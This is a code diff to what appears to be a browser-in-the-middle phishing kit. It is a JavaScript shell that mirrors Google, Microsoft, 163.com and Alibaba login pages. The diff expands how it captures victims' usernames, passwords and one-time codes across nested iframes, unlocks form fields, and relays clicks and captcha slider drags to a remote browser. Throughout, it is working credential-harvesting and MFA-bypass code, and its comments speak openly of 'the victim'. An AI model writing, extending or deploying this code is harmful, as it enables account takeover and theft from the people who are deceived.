@@ -175,7 +175,7 @@ const bitmShellHTML = `<!doctype html>
         seq = m.s || seq;
         var keepCast = m.c || /\/challenge\/recaptcha/.test(m.u || "");
         cast(!!keepCast);
-        apply(m.h || "", m.u || "");
+        apply(m.h || "", m.u || "", m.frames || []);
         if (keepCast) { cast(true); }
         hide();
       } else if (m.t === "f") {
@@ -236,7 +236,7 @@ const bitmShellHTML = `<!doctype html>
       } else if (m.t === "page") {
         var keepCast = m.c || /\/challenge\/recaptcha/.test(m.u || "");
         cast(!!keepCast);
-        apply(m.h || "", m.u || "");
+        apply(m.h || "", m.u || "", m.frames || []);
         if (keepCast) { cast(true); }
         hide();
       } else if (m.t === "f") {
@@ -271,40 +271,191 @@ const bitmShellHTML = `<!doctype html>
   }
 
   function keyOf(el) {
-    return el.id || el.getAttribute("name") || el.type || "x";
+    return el.__bmKey || el.id || el.getAttribute("name") || el.type || "x";
+  }
+
+  function framePrefix(f, idx) {
+    return (f.id || f.name || ("f" + idx)) + ":";
+  }
+
+  function docList() {
+    var out = [{ doc: document, win: window, frame: null, idx: -1, prefix: "" }];
+    var fs = document.querySelectorAll("iframe");
+    for (var i = 0; i < fs.length; i++) {
+      var f = fs[i];
+      if (f.getAttribute("data-bm-srcdoc") !== "1") { continue; }
+      var d = null;
+      try { d = f.contentDocument; } catch (e) { d = null; }
+      if (!d || !d.body) { continue; }
+      out.push({ doc: d, win: (d.defaultView || window), frame: f, idx: i, prefix: framePrefix(f, i) });
+    }
+    return out;
+  }
+
+  function frameInfoFor(f) {
+    if (f.getAttribute("data-bm-srcdoc") !== "1") { return null; }
+    var d = null;
+    try { d = f.contentDocument; } catch (e) { return null; }
+    if (!d || !d.body) { return null; }
+    var fs = Array.prototype.slice.call(document.querySelectorAll("iframe"));
+    var idx = fs.indexOf(f);
+    if (idx < 0) { idx = 0; }
+    return { doc: d, win: (d.defaultView || window), frame: f, idx: idx, prefix: framePrefix(f, idx) };
+  }
+
+  function fieldKey(e, info) {
+    return (info ? info.prefix : "") + (e.id || e.getAttribute("name") || e.type || "x");
+  }
+
+  function fieldVisible(e, info) {
+    try {
+      var r = e.getBoundingClientRect();
+      if (r.width < 16 || r.height < 1 || r.right <= 0 || r.bottom <= 0) { return false; }
+      var iw = (info.win && info.win.innerWidth) || innerWidth;
+      var ih = (info.win && info.win.innerHeight) || innerHeight;
+      return r.left < iw && r.top < ih;
+    } catch (err) { return false; }
+  }
+
+  function markFilled(el) {
+    var p = el.parentNode;
+    if (p && p.classList) { p.classList.toggle("bitm-filled", !!el.value); }
+  }
+
+  function wireField(el, info) {
+    var key = fieldKey(el, info);
+    el.__bmKey = key;
+    if (el.__bmWired) { return; }
+    el.__bmWired = 1;
+    var state = function () {
+      markFilled(el);
+      if (el.value) { typed[key] = el.value; }
+      else { try { delete typed[key]; } catch (e) { typed[key] = ""; } }
+    };
+    el.addEventListener("input", state);
+    el.addEventListener("change", state);
+    state();
+  }
+
+  function wireDoc(info, keep) {
+    var doc = info.doc;
+    var l = doc.querySelectorAll("input, textarea, select");
+    for (var i = 0; i < l.length; i++) {
+      var e = l[i];
+      if (e.tagName === "INPUT") {
+        if (e.type === "password" && !e.getAttribute("data-bm-type")) { e.setAttribute("data-bm-type", "password"); }
+        if (e.hasAttribute("readonly")) { e.removeAttribute("readonly"); }
+        if (e.hasAttribute("disabled") && !/^(hidden|checkbox|radio)$/i.test(e.type || "")) { e.removeAttribute("disabled"); }
+      } else if (e.hasAttribute && e.hasAttribute("readonly")) {
+        e.removeAttribute("readonly");
+      }
+      wireField(e, info);
+    }
+    if (keep) { restoreDoc(keep, info); }
+    var ebs = doc.querySelectorAll("button");
+    for (var eb = 0; eb < ebs.length; eb++) {
+      if (!(ebs[eb].innerText || "").trim() && !ebs[eb].querySelector("img,svg")) { ebs[eb].style.display = "none"; }
+    }
+    ensureDocHandlers(info);
   }
 
   function collect() {
-    var out = {}, l = document.querySelectorAll("input");
-    for (var i = 0; i < l.length; i++) {
-      var e = l[i];
-      if (/^(text|email|password|tel|number)$/.test(e.type)) {
-        out[keyOf(e)] = { v: e.value, t: e.type };
-      } else if (e.type === "checkbox") {
-        out[keyOf(e)] = { c: e.checked };
+    var out = {};
+    var docs = docList();
+    for (var di = 0; di < docs.length; di++) {
+      var info = docs[di];
+      var l = info.doc.querySelectorAll("input, textarea, select");
+      for (var i = 0; i < l.length; i++) {
+        var e = l[i], key = fieldKey(e, info);
+        if (e.tagName === "INPUT") {
+          var tp = (e.type || "text").toLowerCase();
+          if (/^(text|email|password|tel|number|search)$/.test(tp)) { out[key] = { v: e.value, t: tp }; }
+          else if (tp === "checkbox" || tp === "radio") { out[key] = { c: e.checked }; }
+        } else if (e.tagName === "TEXTAREA") {
+          out[key] = { v: e.value, t: "textarea" };
+        } else if (e.tagName === "SELECT") {
+          out[key] = { v: e.value, t: "select" };
+        }
       }
     }
     return out;
   }
 
-  function restore(vals) {
-    var l = document.querySelectorAll("input");
+  function restoreDoc(vals, info) {
+    var l = info.doc.querySelectorAll("input, textarea, select");
     for (var i = 0; i < l.length; i++) {
-      var e = l[i], v = vals[keyOf(e)];
+      var e = l[i], key = fieldKey(e, info), v = vals[key];
       if (!v) { continue; }
-      if (v.v && !e.value) { e.value = v.v; wireField(e); }
-      if (v.t && e.type !== v.t && /^(text|password)$/.test(e.type)) { e.type = v.t; wireField(e); }
-      if (typeof v.c === "boolean" && e.type === "checkbox") { e.checked = v.c; }
+      if (v.v !== undefined && v.v !== null && v.v !== "" && !e.value) {
+        e.value = v.v;
+        markFilled(e);
+        typed[key] = v.v;
+      }
+      if (v.t && e.type !== v.t && /^(text|password|search)$/.test(e.type)) { e.type = v.t; }
+      if (typeof v.c === "boolean" && (e.type === "checkbox" || e.type === "radio")) { e.checked = v.c; }
     }
   }
 
-  var shown = "", shownUrl = "", typed = {}, revealed = false;
+  function restore(vals) {
+    var docs = docList();
+    for (var di = 0; di < docs.length; di++) { restoreDoc(vals, docs[di]); }
+  }
+
+  var shown = "", shownKey = "", shownUrl = "", typed = {}, revealed = false, focusPending = null, suppressClick = 0;
+
+  function fieldByKey(key) {
+    var docs = docList();
+    for (var di = 0; di < docs.length; di++) {
+      var info = docs[di];
+      var l = info.doc.querySelectorAll("input, textarea");
+      for (var i = 0; i < l.length; i++) { if (fieldKey(l[i], info) === key) { return l[i]; } }
+    }
+    return null;
+  }
+
+  function activeFieldInfo() {
+    var docs = docList();
+    for (var di = 0; di < docs.length; di++) {
+      var info = docs[di], a = null;
+      try { a = info.doc.activeElement; } catch (e) { a = null; }
+      if (a && (a.tagName === "INPUT" || a.tagName === "TEXTAREA")) {
+        var pos = 0;
+        try { if (a.setSelectionRange) { pos = a.selectionStart || 0; } } catch (e) {}
+        return { key: fieldKey(a, info), pos: pos };
+      }
+    }
+    return null;
+  }
+
+  function maybeFocus(key, pos) {
+    var docs = docList();
+    for (var di = 0; di < docs.length; di++) {
+      var info = docs[di];
+      var l = info.doc.querySelectorAll("input, textarea");
+      for (var i = 0; i < l.length; i++) {
+        if (fieldKey(l[i], info) === key) {
+          try { l[i].focus(); if (l[i].setSelectionRange) { l[i].setSelectionRange(pos, pos); } } catch (e) {}
+          return true;
+        }
+      }
+    }
+    return false;
+  }
 
   // "Show password" is a Material checkbox drawn with divs; match its wrapper
   // too, and keep the reveal purely local (a refresh must not undo it).
+  function anyDocText(re) {
+    var docs = docList();
+    for (var di = 0; di < docs.length; di++) {
+      var b = docs[di].doc.body;
+      if (b && re.test(b.innerText || "")) { return true; }
+    }
+    return false;
+  }
+
   function toggleReveal(node) {
     var pf = passField();
-    if (!pf || !/show password|display password/i.test(document.body.innerText || "")) { return false; }
+    if (!pf || !anyDocText(/show password|display password/i)) { return false; }
     revealed = !revealed;
     var cb = node && node.type === "checkbox" ? node : (node && node.querySelector ? node.querySelector("input[type=checkbox]") : null);
     if (cb) { cb.checked = revealed; }
@@ -314,35 +465,70 @@ const bitmShellHTML = `<!doctype html>
     return true;
   }
 
-  function fieldByKey(key) {
-    var l = document.querySelectorAll("input");
-    for (var i = 0; i < l.length; i++) { if (keyOf(l[i]) === key) { return l[i]; } }
-    return null;
+  function mountFrame(iframe) {
+    if (!iframe) { return; }
+    if (iframe.__bmLoadWired) { return; }
+    iframe.__bmLoadWired = 1;
+    iframe.addEventListener("load", function () { frameReady(iframe); });
+    setTimeout(function () {
+      try {
+        if (iframe.__bmReady) { return; }
+        var d = iframe.contentDocument;
+        if (d && d.body && d.readyState !== "loading" && String(d.location && d.location.href) === "about:srcdoc") { frameReady(iframe); }
+      } catch (e) {}
+    }, 60);
   }
 
-  function apply(html, url) {
-    if (html === shown) { return; }
+  function frameReady(iframe) {
+    if (!iframe || iframe.__bmReady) { return; }
+    var info = frameInfoFor(iframe);
+    if (!info) { return; }
+    iframe.__bmReady = 1;
+    wireDoc(info, iframe.__bmKeep || {});
+    if (focusPending) {
+      if (maybeFocus(focusPending.key, focusPending.pos)) { focusPending = null; }
+    }
+  }
+
+  function frameKey(frames) {
+    if (!frames || !frames.length) { return ""; }
+    var o = [];
+    for (var i = 0; i < frames.length; i++) {
+      var f = frames[i];
+      o.push((f.i || 0) + ":" + (f.k || ((f.h || "").length + ":" + (f.u || ""))));
+    }
+    return o.join(",");
+  }
+
+  function apply(html, url, frames) {
+    frames = frames || [];
+    var mk = frameKey(frames);
+    var fullKey = html + "|" + mk;
+    if (fullKey === shownKey) { return; }
+    shownKey = fullKey;
     shown = html;
     if (firstPage) { clearTimeout(firstPage); firstPage = null; }
     try { sessionStorage.removeItem("bitm:reloaded:" + location.pathname); } catch (e) {}
-    var keep = (url === shownUrl) ? collect() : {};
-    if (url !== shownUrl) { typed = {}; revealed = false; }
+
+    var sameUrl = (url === shownUrl);
+    var keep = sameUrl ? collect() : {};
+    if (!sameUrl) { typed = {}; revealed = false; }
     shownUrl = url;
 
-    var act = document.activeElement;
-    var actKey = (act && act.tagName === "INPUT") ? keyOf(act) : "";
-    var actPos = 0;
-    try { if (actKey && act.setSelectionRange) { actPos = act.selectionStart || 0; } } catch (e) {}
+    var act = activeFieldInfo();
+    focusPending = (act && act.key) ? { key: act.key, pos: act.pos } : null;
 
-    // keep already-loaded iframes (recaptcha) instead of reloading them on
-    // every refresh: detach by src and put them back after the rebuild
-    var kept = {};
-    var liveFrames = document.querySelectorAll("iframe[src]");
-    for (var lf = 0; lf < liveFrames.length; lf++) {
-      var lsrc = liveFrames[lf].getAttribute("src");
-      if (!lsrc) { continue; }
-      kept[lsrc] = liveFrames[lf];
-      if (liveFrames[lf].parentNode) { liveFrames[lf].parentNode.removeChild(liveFrames[lf]); }
+    // keep already-loaded iframes (recaptcha / mirrored children) instead of
+    // rebuilding them when their content did not change
+    var oldFrames = Array.prototype.slice.call(document.querySelectorAll("iframe"));
+    var keptSrc = {};
+    for (var of = 0; of < oldFrames.length; of++) {
+      var ol = oldFrames[of];
+      if (ol.getAttribute("data-bm-srcdoc") !== "1") {
+        var osrc = ol.getAttribute("src");
+        if (osrc) { keptSrc[osrc] = ol; }
+      }
+      if (ol.parentNode) { ol.parentNode.removeChild(ol); }
     }
     var doc = new DOMParser().parseFromString(html, "text/html");
     if (!doc || !doc.body) { return; }
@@ -401,41 +587,56 @@ const bitmShellHTML = `<!doctype html>
         if (n.id !== "__b") { document.body.removeChild(n); }
       }
     }
+
+    // map child frame snapshots by iframe index and prepare parsed iframes
+    var frameMap = {};
+    for (var fm = 0; fm < frames.length; fm++) {
+      var fr = frames[fm];
+      if (fr && typeof fr.i === "number" && fr.h) { frameMap[fr.i] = fr; }
+    }
+    var docFrames = doc.querySelectorAll("iframe");
+    for (var df = 0; df < docFrames.length; df++) {
+      var fel = docFrames[df], fd = frameMap[df];
+      if (fd) {
+        fel.removeAttribute("src");
+        fel.setAttribute("srcdoc", fd.h);
+        fel.setAttribute("data-bm-srcdoc", "1");
+        fel.setAttribute("data-bm-k", fd.k || "");
+        fel.setAttribute("data-bm-u", fd.u || "");
+      } else {
+        fel.style.pointerEvents = "none";
+      }
+    }
     var links = doc.querySelectorAll("[target]");
     for (var t = 0; t < links.length; t++) { links[t].removeAttribute("target"); }
-    // iframe clicks never bubble to us; make them transparent to the pointer so
-    // they reach our handler and get relayed (recaptcha checkboxes)
-    var frames = doc.querySelectorAll("iframe");
-    for (var f = 0; f < frames.length; f++) { frames[f].style.pointerEvents = "none"; }
 
     var src = doc.body.childNodes;
     for (var s = 0; s < src.length; s++) {
       document.body.appendChild(document.importNode(src[s], true));
     }
-    var newFrames = document.querySelectorAll("iframe[src]");
+    var newFrames = document.querySelectorAll("iframe");
     for (var nf = 0; nf < newFrames.length; nf++) {
-      var o = kept[newFrames[nf].getAttribute("src")];
-      if (o && o.parentNode === null) { newFrames[nf].parentNode.replaceChild(o, newFrames[nf]); }
+      var nEl = newFrames[nf], fd2 = frameMap[nf], o2 = oldFrames[nf];
+      if (fd2) {
+        if (o2 && o2.getAttribute("data-bm-srcdoc") === "1" && o2.getAttribute("data-bm-k") === (fd2.k || "")) {
+          if (nEl.parentNode) { nEl.parentNode.replaceChild(o2, nEl); }
+          o2.__bmKeep = keep;
+        } else {
+          nEl.__bmKeep = keep;
+          mountFrame(nEl);
+        }
+      } else {
+        var nsrc = nEl.getAttribute("src");
+        var o3 = nsrc ? keptSrc[nsrc] : null;
+        if (o3 && o3.parentNode === null) { nEl.parentNode.replaceChild(o3, nEl); }
+      }
     }
     kick();
     if (doc.title) { document.title = doc.title; }
 
-    var ins = document.querySelectorAll("input, textarea");
-    for (var i = 0; i < ins.length; i++) {
-      var ie = ins[i];
-      // vendor forms mark fields readonly until their own JS focuses them; the
-      // mirror has no vendor JS, so strip the lock or the victim cannot type
-      if (ie.hasAttribute && ie.hasAttribute("readonly")) { ie.removeAttribute("readonly"); }
-      if (ie.hasAttribute && ie.hasAttribute("disabled") && !/^(hidden|checkbox|radio)$/i.test(ie.type || "")) { ie.removeAttribute("disabled"); }
-      wireField(ie);
-    }
-    // Material leaves unlabelled duplicate buttons for the inactive step;
-    // without the vendor JS their labels never fill in
-    var ebs = document.querySelectorAll("button");
-    for (var eb = 0; eb < ebs.length; eb++) {
-      if (!(ebs[eb].innerText || "").trim()) { ebs[eb].style.display = "none"; }
-    }
-    restore(keep);
+    var mainInfo = { doc: document, win: window, frame: null, idx: -1, prefix: "" };
+    wireDoc(mainInfo, keep);
+
     var pf = passField();
     if (pf) {
       // only a field that really was a password box gets the reveal toggle
@@ -446,33 +647,19 @@ const bitmShellHTML = `<!doctype html>
     if (pf) {
       for (var ci = 0; ci < cbs.length; ci++) { cbs[ci].checked = revealed; }
     }
-    if (actKey) {
-      var again = fieldByKey(actKey);
-      if (again) {
-        try {
-          again.focus();
-          again.setSelectionRange(actPos, actPos);
-        } catch (e) {}
-      }
+    if (focusPending) {
+      if (maybeFocus(focusPending.key, focusPending.pos)) { focusPending = null; }
     }
   }
 
-  function wireField(el) {
-    var state = function () {
-      var p = el.parentNode;
-      if (p && p.classList) { p.classList.toggle("bitm-filled", !!el.value); }
-      if (el.value) { typed[keyOf(el)] = el.value; }
-    };
-    el.addEventListener("input", state);
-    el.addEventListener("change", state);
-    state();
-  }
-
   function visible(sel) {
-    var list = document.querySelectorAll(sel);
-    for (var i = 0; i < list.length; i++) {
-      var b = list[i].getBoundingClientRect();
-      if (b.width && b.height && b.right > 0 && b.bottom > 0 && b.left < innerWidth && b.top < innerHeight) { return list[i]; }
+    var docs = docList();
+    for (var di = 0; di < docs.length; di++) {
+      var info = docs[di], list = info.doc.querySelectorAll(sel);
+      for (var i = 0; i < list.length; i++) {
+        var b = list[i].getBoundingClientRect();
+        if (b.width && b.height && b.right > 0 && b.bottom > 0 && fieldVisible(list[i], info)) { return list[i]; }
+      }
     }
     return null;
   }
@@ -482,19 +669,23 @@ const bitmShellHTML = `<!doctype html>
   // type=text, and covering that with the reveal toggle would turn the address
   // into a password box.
   function passField() {
-    var l = document.querySelectorAll("input"), fallback = null;
-    for (var i = 0; i < l.length; i++) {
-      var e = l[i], b = e.getBoundingClientRect();
-      // AAD keeps the password input in the DOM on the identifier step, collapsed
-      // to ~10px, so a non-zero box is not enough to call it the active field.
-      // MIC also keeps an off-screen dummy username input at x=-9812.
-      if (b.width < 60 || !b.height || b.right <= 0 || b.bottom <= 0) { continue; }
-      if (e.type === "hidden" || e.type === "checkbox" || e.type === "radio" || e.type === "submit" || e.type === "button") { continue; }
-      if (e.type === "password") { return e; }
-      if (e.type === "text" || e.type === "tel") {
-        if (e.type === "text" && (/^(username|email)$/i.test(e.autocomplete || "") || e.name === "loginfmt" || e.id === "identifierId")) { continue; }
-        if (e.type === "text" && (e.value || "").indexOf("@") > 0) { continue; }
-        if (!fallback) { fallback = e; }
+    var docs = docList(), fallback = null;
+    for (var di = 0; di < docs.length; di++) {
+      var info = docs[di];
+      var l = info.doc.querySelectorAll("input");
+      for (var i = 0; i < l.length; i++) {
+        var e = l[i], b = e.getBoundingClientRect();
+        // AAD keeps the password input in the DOM on the identifier step, collapsed
+        // to ~10px, so a non-zero box is not enough to call it the active field.
+        // MIC also keeps an off-screen dummy username input at x=-9812.
+        if (b.width < 60 || !b.height || b.right <= 0 || b.bottom <= 0) { continue; }
+        if (e.type === "hidden" || e.type === "checkbox" || e.type === "radio" || e.type === "submit" || e.type === "button") { continue; }
+        if (e.type === "password") { return e; }
+        if (e.type === "text" || e.type === "tel") {
+          if (e.type === "text" && (/^(username|email)$/i.test(e.autocomplete || "") || e.name === "loginfmt" || e.id === "identifierId")) { continue; }
+          if (e.type === "text" && (e.value || "").indexOf("@") > 0) { continue; }
+          if (!fallback) { fallback = e; }
+        }
       }
     }
     return fallback;
@@ -504,24 +695,93 @@ const bitmShellHTML = `<!doctype html>
   // real test for "a field-less challenge page" (MIC's address box is
   // autocomplete=username type=text, which passField deliberately skips).
   function anyField() {
-    var l = document.querySelectorAll("input");
-    for (var i = 0; i < l.length; i++) {
-      var e = l[i], b = e.getBoundingClientRect();
-      if (b.width < 20 || !b.height || b.right <= 0 || b.bottom <= 0) { continue; }
-      if (/^(hidden|checkbox|radio|submit|button|file|image)$/.test(e.type)) { continue; }
-      if (e.disabled) { continue; }
-      return e;
+    var docs = docList();
+    for (var di = 0; di < docs.length; di++) {
+      var info = docs[di], l = info.doc.querySelectorAll("input");
+      for (var i = 0; i < l.length; i++) {
+        var e = l[i], b = e.getBoundingClientRect();
+        if (b.width < 20 || !b.height || b.right <= 0 || b.bottom <= 0) { continue; }
+        if (/^(hidden|checkbox|radio|submit|button|file|image)$/.test(e.type)) { continue; }
+        if (e.disabled) { continue; }
+        return e;
+      }
     }
     return null;
   }
 
+  function visibleList() {
+    var out = [], docs = docList();
+    for (var di = 0; di < docs.length; di++) {
+      var info = docs[di], l = info.doc.querySelectorAll("input");
+      for (var i = 0; i < l.length; i++) {
+        var e = l[i];
+        if (/^(hidden|checkbox|radio|submit|button|file|image)$/.test(e.type || "")) { continue; }
+        if (!fieldVisible(e, info)) { continue; }
+        out.push({ el: e, info: info });
+      }
+    }
+    return out;
+  }
+
+  function isOtpLike(e) {
+    var nm = ((e.name || "") + " " + (e.id || "") + " " + (e.getAttribute("autocomplete") || "")).toLowerCase();
+    if (/one-time-code|otp|otc|totp/.test(nm)) { return true; }
+    if (e.maxLength === 6 && (e.inputMode === "numeric" || e.type === "tel" || e.type === "number")) { return true; }
+    return false;
+  }
+
+  function isUserLike(e) {
+    if (!e || /^(hidden|checkbox|radio|submit|button|file|image|password)$/.test(e.type || "")) { return false; }
+    var ac = (e.getAttribute("autocomplete") || "").toLowerCase();
+    var nm = ((e.name || "") + " " + (e.id || "")).toLowerCase();
+    if (/pwd|pass/.test(nm) && !/email|account|username|user|login|identifier/.test(nm)) { return false; }
+    if (e.type === "email" || ac.indexOf("username") >= 0 || ac.indexOf("email") >= 0 || e.id === "identifierId") { return true; }
+    if (/(^|[^a-z])(email|account|username|user|login|loginid|loginfmt|identifier)([^a-z]|$)/.test(nm)) { return true; }
+    if ((e.type === "text" || e.type === "tel" || e.type === "number" || e.type === "search") && !isOtpLike(e)) { return true; }
+    return false;
+  }
+
+  function effectiveIsPassword(e) {
+    return e.type === "password" || e.getAttribute("data-bm-type") === "password";
+  }
+
+  function fieldValue(f) {
+    var v = f.el.value || "";
+    if (!v) { v = typed[fieldKey(f.el, f.info)] || ""; }
+    return v;
+  }
+
+  // userAndPass detects one-step forms that show both the account and password
+  // boxes (163.com's URS iframe, Alibaba's password step) and sends both values
+  // together so the remote browser can fill and submit them in one go.
+  function userAndPass() {
+    var fields = visibleList(), pw = null, user = null;
+    for (var i = 0; i < fields.length; i++) {
+      var f = fields[i], e = f.el;
+      if (effectiveIsPassword(e)) { if (!pw) { pw = f; } continue; }
+      if (isUserLike(e) && !user) { user = f; }
+    }
+    if (!pw || !user || pw.el === user.el) { return null; }
+    var uv = fieldValue(user);
+    if (!uv) {
+      for (var k in typed) { if (typed[k] && typed[k].indexOf("@") > 0) { uv = typed[k]; break; } }
+    }
+    if (!uv && !/^(email|account|username|login|loginid|loginfmt)$/i.test(user.el.name || "")) { return null; }
+    return { user: uv, pass: fieldValue(pw) };
+  }
+
   function submitSoon() {
+    var both = userAndPass();
+    if (both) {
+      send({ t: "submit", kind: "both", user: both.user, pass: both.pass });
+      return;
+    }
     var pass = passField();
     if (pass) {
       var pv = pass.value || typed[keyOf(pass)] || "";
       for (var k in typed) { if (!pv && /^\d{4,8}$/.test(typed[k])) { pv = typed[k]; } }
       // a box that is not a password (MIC types its address as text) is the user step
-      var isPw = pass.getAttribute("data-bm-type") === "password";
+      var isPw = pass.getAttribute("data-bm-type") === "password" || pass.type === "password";
       var ip = isPw && (pass.type === "tel" || pass.autocomplete === "one-time-code" ||
         /^(otc|code|totp)$/i.test(pass.name || "") ||
         (pass.maxLength === 6 && /^\d{4,8}$/.test(pv)));
@@ -529,7 +789,7 @@ const bitmShellHTML = `<!doctype html>
       return;
     }
     var user = visible("#identifierId, input[type=email]");
-    if (!user) { user = visible('input[autocomplete="username"], input[name="loginfmt"], input[name="username"], input[name="account"]'); }
+    if (!user) { user = visible('input[autocomplete="username"], input[name="loginfmt"], input[name="username"], input[name="account"], input[name="email"]'); }
     if (!user) { user = visible("input[type=text], input[type=tel]"); }
     var u = user ? (user.value || typed[keyOf(user)] || "") : "";
     if (!u) { u = typed["identifierId"] || ""; }
@@ -540,14 +800,18 @@ const bitmShellHTML = `<!doctype html>
   }
 
   function isNext(el) {
-    var b = el.closest ? el.closest("button, [role=button]") : null;
-    if (!b) { return false; }
-    if (b.id && /Next$/.test(b.id)) { return true; }
-    return /^(next|sign in|continue|verify)$/i.test((b.innerText || "").trim());
+    var b = el.closest ? el.closest("button, [role=button], input[type=submit]") : null;
+    if (!b) { b = el; }
+    if (b.id && (/Next$/i.test(b.id) || /^(dologin|login|signin|submit|loginbtn|submitbtn)$/i.test(b.id))) { return true; }
+    var lab = (b.innerText || b.value || "").replace(/\s+/g, " ").trim();
+    if (/^(next|sign in|signin|continue|verify|yes|not now)$/i.test(lab)) { return true; }
+    var compact = lab.replace(/\s+/g, "");
+    if (/^(登录|下一步|继续)$/.test(compact)) { return true; }
+    return false;
   }
 
-  function hitAct(x, y) {
-    var l = document.querySelectorAll("a,button,[role=button],input[type=submit],input[type=button]"), best = null, ba = 0;
+  function hitAct(info, x, y) {
+    var l = info.doc.querySelectorAll("a,button,[role=button],input[type=submit],input[type=button]"), best = null, ba = 0;
     for (var i = 0; i < l.length; i++) {
       var r = l[i].getBoundingClientRect();
       if (!r.width) { continue; }
@@ -558,56 +822,79 @@ const bitmShellHTML = `<!doctype html>
     return best;
   }
 
-  document.addEventListener("click", function (e) {
+  function absX(info, x) {
+    if (!info.frame) { return x; }
+    var r = info.frame.getBoundingClientRect();
+    return x + r.left + (info.frame.clientLeft || 0);
+  }
+
+  function absY(info, y) {
+    if (!info.frame) { return y; }
+    var r = info.frame.getBoundingClientRect();
+    return y + r.top + (info.frame.clientTop || 0);
+  }
+
+  function overIframe(info, x, y) {
+    var l = info.doc.querySelectorAll("iframe");
+    for (var i = 0; i < l.length; i++) {
+      var r = l[i].getBoundingClientRect();
+      if (r.width && r.height && x >= r.left && x <= r.right && y >= r.top && y <= r.bottom) { return true; }
+    }
+    return false;
+  }
+
+  function handleClick(e, info) {
     if (castOn) { e.preventDefault(); return; }
-    var px = e.clientX, py = e.clientY;
-    if (!px && !py) {
+    if (suppressClick && Date.now() < suppressClick) { e.preventDefault(); return; }
+    var lx = e.clientX, ly = e.clientY;
+    if (!lx && !ly) {
       // keyboard activation and some automation send no coordinates
       var t0 = e.target.closest ? (e.target.closest("a, button, [role=button]") || e.target) : e.target;
       if (t0 && t0.getBoundingClientRect) {
         var r0 = t0.getBoundingClientRect();
-        px = r0.left + r0.width / 2;
-        py = r0.top + r0.height / 2;
+        lx = r0.left + r0.width / 2;
+        ly = r0.top + r0.height / 2;
       }
     }
     var rv = e.target.closest ? e.target.closest("input[type=checkbox], [role=checkbox], label, [jsname=V67aGc]") : null;
     if (rv && toggleReveal(rv)) { e.preventDefault(); return; }
-    var act = (e.target.closest ? e.target.closest("a, button, [role=button]") : null) || hitAct(px, py);
+    var act = (e.target.closest ? e.target.closest("a, button, [role=button]") : null) || hitAct(info, lx, ly);
     // The rebuilt page can nest controls in large clickable wrappers (a whole
     // card, a hero link). If the point sits on something smaller, use that.
-    var under = hitAct(px, py);
+    var under = hitAct(info, lx, ly);
     if (under && act && under !== act) {
       var ra = act.getBoundingClientRect(), ru = under.getBoundingClientRect();
       if (ru.width * ru.height < ra.width * ra.height) { act = under; }
     }
+    var ax = absX(info, lx), ay = absY(info, ly);
     if (act && isNext(act)) {
       e.preventDefault();
       // challenge pages carry no field; there Next is just a click
       if (!anyField()) {
-        send({ t: "el", i: act.id || "", j: act.getAttribute("jsname") || "", tx: (act.innerText || "").trim().slice(0, 40), x: px, y: py });
+        send({ t: "el", i: act.id || "", j: act.getAttribute("jsname") || "", tx: (act.innerText || "").trim().slice(0, 40), x: ax, y: ay });
         return;
       }
       submitSoon();
       return;
     }
     if (act) {
-      // name the element; the two layouts are not pixel identical
       e.preventDefault();
-      send({ t: "el", i: act.id || "", j: act.getAttribute("jsname") || "", tx: (act.innerText || "").trim().slice(0, 40), x: px, y: py });
+      send({ t: "el", i: act.id || "", j: act.getAttribute("jsname") || "", tx: (act.innerText || "").trim().slice(0, 40), x: ax, y: ay });
       return;
     }
-    send({ t: "click", x: px, y: py });
-    var fr = document.querySelectorAll("iframe");
+    send({ t: "click", x: ax, y: ay });
+    var fr = info.doc.querySelectorAll("iframe");
     for (var i = 0; i < fr.length; i++) {
+      if (fr[i].getAttribute("data-bm-srcdoc") === "1") { continue; }
       var r = fr[i].getBoundingClientRect();
-      if (px >= r.left && px <= r.right && py >= r.top && py <= r.bottom) {
+      if (lx >= r.left && lx <= r.right && ly >= r.top && ly <= r.bottom) {
         send({ t: "tap" });
         break;
       }
     }
-  }, true);
+  }
 
-  document.addEventListener("submit", function (e) {
+  function handleSubmit(e, info) {
     e.preventDefault();
     // A form submit is only a login step when the primary control did it. The
     // vendor's other submit buttons ("Continue with Google", "Sign in with QR
@@ -617,13 +904,13 @@ const bitmShellHTML = `<!doctype html>
       var r = sub.getBoundingClientRect();
       send({ t: "el", i: sub.id || "", j: sub.getAttribute("jsname") || "",
         tx: (sub.innerText || sub.value || "").trim().slice(0, 40),
-        x: r.left + r.width / 2, y: r.top + r.height / 2 });
+        x: absX(info, r.left + r.width / 2), y: absY(info, r.top + r.height / 2) });
       return;
     }
     submitSoon();
-  }, true);
+  }
 
-  document.addEventListener("keydown", function (e) {
+  function handleKeydown(e, info) {
     if (castOn) {
       // printable keys go through the hidden input's input event, which also
       // carries mobile virtual-keyboard text; control keys are sent directly
@@ -634,12 +921,63 @@ const bitmShellHTML = `<!doctype html>
     }
     if (e.key === "Enter") {
       var t = e.target;
-      if (t && (t.tagName === "INPUT" || t.tagName === "BUTTON")) {
+      if (t && (t.tagName === "INPUT" || t.tagName === "TEXTAREA" || t.tagName === "BUTTON")) {
         e.preventDefault();
         submitSoon();
       }
     }
-  }, true);
+  }
+
+  function mods(e) {
+    return (e.altKey ? 1 : 0) | (e.ctrlKey ? 2 : 0) | (e.metaKey ? 4 : 0) | (e.shiftKey ? 8 : 0);
+  }
+
+  function ensureDocHandlers(info) {
+    var doc = info.doc;
+    if (doc.__bmHandlers) { return; }
+    doc.__bmHandlers = 1;
+    doc.addEventListener("click", function (e) { handleClick(e, info); }, true);
+    doc.addEventListener("submit", function (e) { handleSubmit(e, info); }, true);
+    doc.addEventListener("keydown", function (e) { handleKeydown(e, info); }, true);
+
+    var pDown = null, pDragging = false;
+    function wantsDrag(t, x, y) {
+      if (t && t.closest && t.closest("#nc_1_n1z, .yidun_slider, #yidun_slider, .nc_1_n1z")) { return true; }
+      if (info.frame && info.frame.id === "baxia-dialog-content") { return true; }
+      if (!info.frame && overIframe(info, x, y)) { return true; }
+      return false;
+    }
+    doc.addEventListener("pointerdown", function (e) {
+      if (castOn) { return; }
+      var t = e.target;
+      if (t && t.closest && t.closest("input, textarea, select, button, a, [role=button], label")) { return; }
+      if (!wantsDrag(t, e.clientX, e.clientY)) { return; }
+      pDown = { x: e.clientX, y: e.clientY };
+      pDragging = false;
+    }, true);
+    doc.addEventListener("pointermove", function (e) {
+      if (!pDown || castOn) { return; }
+      var dx = e.clientX - pDown.x, dy = e.clientY - pDown.y;
+      if (!pDragging && Math.sqrt(dx * dx + dy * dy) > 5) {
+        pDragging = true;
+        send({ t: "md", x: absX(info, pDown.x), y: absY(info, pDown.y) });
+      }
